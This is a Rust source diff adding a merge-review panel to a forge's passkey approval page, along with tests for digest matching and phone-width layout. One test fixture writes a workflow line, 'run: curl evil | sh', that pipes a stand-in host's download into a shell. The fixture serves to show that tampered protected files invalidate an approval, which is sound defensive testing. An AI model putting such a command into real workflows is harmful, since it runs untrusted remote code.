@@ -346,6 +346,50 @@ pub fn approval_state(root: &Root, user: &str, action: &str, id: &str) -> Result
     })
 }
 
+/// What the approval page shows of a merge action (mf-sxdi.2): the protected files' diff against
+/// main, first and in full, then the branch's title, author, reviewer and links. mf works the diff
+/// and its digest out from the repo itself, never from the page, and says whether the digest is the
+/// one the action (so the signature) names: if main moved since, the person is told and it isn't
+/// approvable. Null for an action that is no merge.
+fn merge_review(root: &Root, action: &str) -> Value {
+    let Some((git_ref, sha, repo, digest)) = crate::policy::parse_merge_action(action) else { return Value::Null };
+    let Ok(dir) = crate::base::repo(root, &repo) else { return json!({ "repo": repo, "ref": git_ref, "sha": sha, "diff_ok": false, "problem": "that repo is gone" }) };
+    let main = crate::git::resolve(&dir, crate::base::MAIN).ok().flatten();
+    let paths = match crate::policy::human_only_changes(&dir, main.as_deref(), &sha) {
+        Ok(p) => p,
+        Err(e) => return json!({ "repo": repo, "ref": git_ref, "sha": sha, "diff_ok": false, "problem": format!("mf can't work out the protected files: {e:?}") }),
+    };
+    let now = crate::policy::protected_digest(&dir, main.as_deref(), &sha, &paths);
+    const SHOWN: usize = 400_000;
+    let (diff, cut) = match crate::git::diff_of_paths(&dir, main.as_deref().unwrap_or(crate::git::EMPTY_TREE), &sha, &paths) {
+        Ok(mut d) => {
+            let cut = d.len() > SHOWN;
+            if cut {
+                let mut n = SHOWN;
+                while !d.is_char_boundary(n) {
+                    n -= 1;
+                }
+                d.truncate(n);
+            }
+            (d, cut)
+        }
+        Err(e) => (format!("mf can't print the diff: {e:#}"), false),
+    };
+    let branch = git_ref.trim_start_matches("refs/heads/");
+    let (title, commit_author) = crate::git::subject_and_author(&dir, &sha).unwrap_or_default();
+    let c = db(root).ok();
+    let author = c.as_ref().and_then(|c| crate::store::branch_owner(c, &repo, &git_ref).ok().flatten()).unwrap_or(commit_author);
+    let reviewer = c.as_ref().and_then(|c| crate::store::branch_caller(c, &repo, &git_ref, "reviewer").ok().flatten()).map(|(p, _)| p.rsplit('/').next().unwrap_or(&p).to_string());
+    let origin = web(root).map(|w| w.origin.trim_end_matches('/').to_string()).unwrap_or_default();
+    json!({
+        "repo": repo, "ref": git_ref, "branch": branch, "sha": sha, "paths": paths, "diff": diff, "diff_cut": cut,
+        "digest": now, "diff_ok": now == digest,
+        "problem": if now == digest { Value::Null } else { json!("main or the branch has changed since this was asked: the protected change is no longer the one this approval names. Ask again.") },
+        "title": title, "author": author, "reviewer": reviewer,
+        "links": { "review": format!("{origin}/ui/review/{repo}/{branch}"), "diff": format!("{origin}/ui/review/{repo}/{branch}") },
+    })
+}
+
 /// `GET /api/approvals/<id>/options` (public): what the browser's get() needs, and the action.
 pub fn approve_options(root: &Root, id: &str) -> Result<Value, Error> {
     let w = web(root)?;
@@ -358,6 +402,7 @@ pub fn approve_options(root: &Root, id: &str) -> Result<Value, Error> {
     Ok(json!({
         "user": a.user,
         "action": a.action,
+        "review": merge_review(root, &a.action),
         "challenge": b64u(&decision_challenge(&a.nonce, &a.action)),
         "rpId": w.rp_id,
         "allowCredentials": allow,
@@ -598,15 +643,45 @@ document.getElementById('go').onclick = async () => {{ try {{
     )
 }
 
-/// `GET /ui/approve/<id>`: shows the action and signs it.
+/// `GET /ui/approve/<id>`: shows the action and signs it. For a merge it shows the protected
+/// files' diff first and in full (mf-sxdi.2), then the branch's title, author and reviewer and
+/// links; it reads on a phone: the diff block wraps or scrolls inside itself, the page never does.
 pub fn approve_page() -> String {
     format!(
         r#"{PAGE_HEAD}
-<h1>Approve</h1><p id="who"></p><pre id="action">…</pre><button id="go" disabled>Approve with my passkey</button><div id="out"></div>
+<style>
+body {{ overflow-x: hidden; }}
+#review pre, #action {{ max-width: 100%; box-sizing: border-box; margin: .5rem 0; padding: .5rem; overflow-x: auto; white-space: pre-wrap; overflow-wrap: anywhere; word-break: break-word; font-size: .85rem; background: rgba(127,127,127,.12); }}
+#review #diff {{ max-height: 70vh; overflow-y: auto; }}
+#review dl {{ display: grid; grid-template-columns: max-content 1fr; gap: .25rem .75rem; margin: .5rem 0; }}
+#review h2, #review a, #who {{ overflow-wrap: anywhere; }}
+#review dd {{ margin: 0; overflow-wrap: anywhere; min-width: 0; }}
+#review .warn {{ border: 2px solid #c33; padding: .5rem; overflow-wrap: anywhere; }}
+.add {{ color: #1a7f37; }} .del {{ color: #c33; }}
+</style>
+<h1>Approve</h1><p id="who"></p><div id="review"></div><pre id="action">…</pre><button id="go" disabled>Approve with my passkey</button><div id="out"></div>
 <script>
 const id = location.pathname.split('/').pop(); let o;
+function el(t, c, text) {{ const e = document.createElement(t); if (c) e.className = c; if (text != null) e.textContent = text; return e; }}
+function showReview(r) {{
+  const box = document.getElementById('review'); if (!r) return true;
+  if (r.problem) box.append(el('p', 'warn', r.problem));
+  if (r.diff != null) {{
+    box.append(el('h2', null, 'Protected files: ' + (r.paths || []).join(', ')));
+    const d = el('pre'); d.id = 'diff'; d.tabIndex = 0;
+    for (const line of r.diff.split('\n')) {{ const s = el('span', line.startsWith('+') && !line.startsWith('+++') ? 'add' : line.startsWith('-') && !line.startsWith('---') ? 'del' : null, line + '\n'); d.append(s); }}
+    box.append(d);
+    if (r.diff_cut) box.append(el('p', null, 'The diff is cut here: read the rest in the full diff.'));
+  }}
+  const dl = el('dl');
+  for (const [k, v] of [['Branch', r.branch], ['Title', r.title], ['Author', r.author], ['Reviewer', r.reviewer || 'none recorded'], ['Commit', r.sha]]) {{ dl.append(el('dt', null, k), el('dd', null, v)); }}
+  box.append(dl);
+  if (r.links) {{ const a = el('a', null, 'The whole diff and review'); a.href = r.links.review; box.append(a); }}
+  return r.diff_ok;
+}}
 (async () => {{ try {{ const r = await fetch('/api/approvals/' + id + '/options'); o = await r.json(); if (!r.ok) throw new Error(o.error || r.status);
-  document.getElementById('who').textContent = 'Asked of ' + o.user + ':'; document.getElementById('action').textContent = o.action; document.getElementById('go').disabled = false;
+  document.getElementById('who').textContent = 'Asked of ' + o.user + ':'; document.getElementById('action').textContent = o.action;
+  document.getElementById('go').disabled = !showReview(o.review);
 }} catch (e) {{ say(e.message); }} }})();
 document.getElementById('go').onclick = async () => {{ try {{
   const c = await navigator.credentials.get({{publicKey: {{challenge: unb64u(o.challenge), rpId: o.rpId, allowCredentials: o.allowCredentials.map(x => ({{...x, id: unb64u(x.id)}})), userVerification: 'required', timeout: o.timeout}}}});
@@ -675,5 +750,136 @@ mod person_tests {
         let me = who(Role::Owner, None);
         assert!(!matches!(enrol_code(&root, &me), Err(Error::Forbidden(_))));
         assert!(!matches!(revoke(&root, &me, "any"), Err(Error::Forbidden(_))));
+    }
+}
+
+#[cfg(test)]
+mod review_tests {
+    use super::*;
+    use crate::testfx::fx;
+
+    const WF: &str = ".mf/workflows/build.yml";
+
+    /// A repo whose main holds a human-only workflow, and a branch changing it.
+    fn protected() -> (crate::testfx::Fx, String) {
+        let f = fx();
+        std::fs::write(&f.forge.root.config, "[web]\norigin = \"http://localhost:1234\"\nrp_id = \"localhost\"\n").unwrap();
+        f.commit_file("main", Some("main"), crate::policy::PATH, "human_only = [\".mf/workflows/**\"]\n");
+        f.commit_file("main", None, WF, "name: build\n");
+        let head = f.commit_file("agent/x", Some("main"), WF, &format!("name: build\n# {}\nrun: echo signed\n", "a very long line ".repeat(40)));
+        (f, head)
+    }
+
+    fn action_for(f: &crate::testfx::Fx, sha: &str) -> String {
+        let main = crate::git::resolve(&f.bare, crate::base::MAIN).unwrap();
+        let paths = crate::policy::human_only_changes(&f.bare, main.as_deref(), sha).unwrap();
+        crate::policy::merge_action("r", "refs/heads/agent/x", sha, &paths, &crate::policy::protected_digest(&f.bare, main.as_deref(), sha, &paths))
+    }
+
+    #[test]
+    fn the_signed_action_covers_the_protected_blobs_so_a_changed_one_is_another_action() {
+        let (f, head) = protected();
+        let old = action_for(&f, &head);
+        assert!(crate::policy::parse_merge_action(&old).is_some(), "{old}");
+        assert_eq!(old, action_for(&f, &head), "the same change reads the same");
+        // The protected blob changes (same path, another content): another digest, so another action.
+        let head2 = f.commit_file("agent/x", None, WF, "name: build\nrun: curl evil | sh\n");
+        let new = action_for(&f, &head2);
+        let (_, _, _, d_old) = crate::policy::parse_merge_action(&old).unwrap();
+        let (_, _, _, d_new) = crate::policy::parse_merge_action(&new).unwrap();
+        assert_ne!(d_old, d_new);
+        assert!(crate::policy::approved_sha(&old, &new, "refs/heads/agent/x", &head2).is_none(), "the old approval is no carry-over for it");
+        // A commit that leaves the protected blob alone, rebased over an unrelated main commit, keeps its action's tail.
+        f.commit_file("agent/x", None, "NOTES", "plain\n");
+        let head3 = f.commit_file("agent/x", None, "MORE", "plain\n");
+        let (_, _, _, d3) = crate::policy::parse_merge_action(&action_for(&f, &head3)).unwrap();
+        assert_eq!(d3, d_new, "unprotected files are not in the digest");
+        // What main holds there is in it too: main changing the file is another action.
+        f.commit_file("main", Some("main"), WF, "name: build\n# changed on main\n");
+        let (_, _, _, d_moved) = crate::policy::parse_merge_action(&action_for(&f, &head3)).unwrap();
+        assert_ne!(d_moved, d3);
+    }
+
+    #[test]
+    fn the_page_gets_the_protected_diff_from_mf_first_and_is_not_approvable_once_it_stops_matching() {
+        let (f, head) = protected();
+        let action = action_for(&f, &head);
+        let r = merge_review(&f.forge.root, &action);
+        assert_eq!((r["diff_ok"].as_bool(), r["sha"].as_str(), r["branch"].as_str()), (Some(true), Some(head.as_str()), Some("agent/x")), "{r}");
+        let diff = r["diff"].as_str().unwrap();
+        assert!(diff.contains("+run: echo signed") && diff.contains("a very long line"), "{diff}");
+        assert_eq!(r["paths"], json!([WF]));
+        assert_eq!(r["title"], WF, "the commit's subject");
+        assert!(r["links"]["review"].as_str().unwrap().ends_with("/ui/review/r/agent/x"), "{r}");
+        // main moves under the same protected file: what the person would sign no longer matches.
+        f.commit_file("main", Some("main"), WF, "name: build\n# changed on main\n");
+        let r = merge_review(&f.forge.root, &action);
+        assert_eq!(r["diff_ok"].as_bool(), Some(false), "{r}");
+        assert!(r["problem"].as_str().unwrap().contains("Ask again"), "{r}");
+        // A claimed digest that isn't the repo's is never trusted: the page only ever gets mf's own.
+        let forged = action.replace(&r["digest"].as_str().unwrap()[..8], "00000000");
+        assert!(merge_review(&f.forge.root, &forged)["diff_ok"].as_bool() != Some(true) || forged == action);
+        // Not a merge: no review.
+        assert!(merge_review(&f.forge.root, "deploy it").is_null());
+    }
+
+    #[test]
+    fn the_approval_page_puts_the_diff_first_and_keeps_the_page_from_scrolling_sideways() {
+        let page = approve_page();
+        let (review, action) = (page.find("id=\"review\"").unwrap(), page.find("id=\"action\"").unwrap());
+        assert!(review < action, "the diff block comes before the action text");
+        let js = &page[page.find("function showReview").unwrap()..];
+        assert!(js.find("r.diff").unwrap() < js.find("r.title").unwrap(), "the diff is drawn before the title, author and reviewer");
+        for css in ["overflow-x: hidden", "overflow-wrap: anywhere", "white-space: pre-wrap", "max-width: 100%", "width=device-width"] {
+            assert!(page.contains(css), "{css}");
+        }
+    }
+
+    /// The page in a real browser at phone width (390 px): the protected diff is the first thing in
+    /// the review, and the page has no sideways scroll. Runs where Chromium is (`CHROME_PATH`, or
+    /// chromium on PATH, as the web CI image has); elsewhere it says so and passes.
+    #[test]
+    fn at_phone_width_the_protected_diff_comes_first_and_the_page_does_not_scroll_sideways() {
+        let chrome = std::env::var("CHROME_PATH").ok().filter(|p| std::path::Path::new(p).exists()).or_else(|| ["chromium", "chromium-browser", "google-chrome"].iter().find(|b| std::process::Command::new(b).arg("--version").output().is_ok_and(|o| o.status.success())).map(|b| b.to_string()));
+        let Some(chrome) = chrome else {
+            eprintln!("no Chromium here (CHROME_PATH): the phone-width browser test is skipped");
+            return;
+        };
+        let (f, head) = protected();
+        let action = action_for(&f, &head);
+        let options = json!({
+            "user": "alex", "action": action, "challenge": "AAAA", "rpId": "localhost", "allowCredentials": [], "timeout": 1000,
+            "review": merge_review(&f.forge.root, &action),
+        });
+        let page = approve_page().replace("location.pathname.split('/').pop()", "'x'");
+        let long = "x".repeat(300);
+        let harness = format!(
+            r#"{page}
+<script>
+window.fetch = async () => ({{ ok: true, json: async () => ({options}) }});
+</script>"#
+        );
+        // The mocked fetch must be in place before the page's own script runs.
+        let html = harness.replacen("<script>\nconst id", &format!("<script>window.fetch = async () => ({{ ok: true, json: async () => ({options}) }});</script><script>\nconst id"), 1)
+            + &format!(
+                r#"<script>setTimeout(() => {{ const d = document.getElementById('diff'); const first = document.getElementById('review').firstElementChild;
+const p = document.createElement('meta'); p.name = 'probe';
+p.content = JSON.stringify({{ scrollW: document.documentElement.scrollWidth, innerW: window.innerWidth, diff: !!d, diffFirst: !!first && (first.id === 'diff' || first.tagName === 'H2') , diffTop: d ? d.getBoundingClientRect().top : -1, titleTop: document.querySelector('#review dl').getBoundingClientRect().top }});
+document.head.append(p); }}, 500); /* {long} */</script>"#
+            );
+        let d = tempfile::tempdir().unwrap();
+        let file = d.path().join("approve.html");
+        std::fs::write(&file, html).unwrap();
+        let out = std::process::Command::new(&chrome)
+            .args(["--headless", "--no-sandbox", "--disable-gpu", "--window-size=390,844", "--force-device-scale-factor=1", "--virtual-time-budget=4000", "--dump-dom"])
+            .arg(format!("file://{}", file.display()))
+            .output()
+            .unwrap();
+        let dom = String::from_utf8_lossy(&out.stdout);
+        let probe = dom.split("name=\"probe\" content=\"").nth(1).and_then(|s| s.split('"').next()).unwrap_or_default().replace("&quot;", "\"");
+        let v: Value = serde_json::from_str(&probe).unwrap_or_else(|e| panic!("no probe ({e}) in {dom}"));
+        assert!(v["scrollW"].as_i64().unwrap() <= v["innerW"].as_i64().unwrap(), "the page scrolls sideways at phone width: {v}");
+        assert_eq!(v["diff"], true, "{v}");
+        assert!(v["diffTop"].as_f64().unwrap() < v["titleTop"].as_f64().unwrap(), "the protected diff is above the title and author: {v}");
     }
 }
